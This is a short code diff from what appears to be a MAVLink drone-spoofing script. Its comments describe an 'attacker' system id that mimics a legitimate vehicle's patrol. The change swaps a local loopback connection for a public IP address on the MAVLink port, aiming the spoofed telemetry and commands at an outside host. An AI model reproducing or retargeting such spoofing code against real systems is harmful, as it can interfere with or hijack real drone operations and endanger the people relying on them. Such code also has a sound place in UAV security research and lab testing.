@@ -69,7 +69,8 @@ def patrol_loop(m, speed, leg_seconds, hb_interval):
 
 def main():
     # 🔧 Hardcoded configuration (mimics legit but different system id)
-    conn_str = "udpout:127.0.0.1:14550"  # connection (leave as you use in your network)
+    # conn_str = "udpout:127.0.0.1:14550"  # connection (leave as you use in your network)
+    conn_str = "udpout:35.154.74.132:14550"  # connection (leave as you use in your network)
     attacker_sysid = 50                  # different system id for the attacker
     speed = 2.0                          # m/s (same patrol speed as legit)
     leg_seconds = 6.0                    # seconds per leg (same duration)
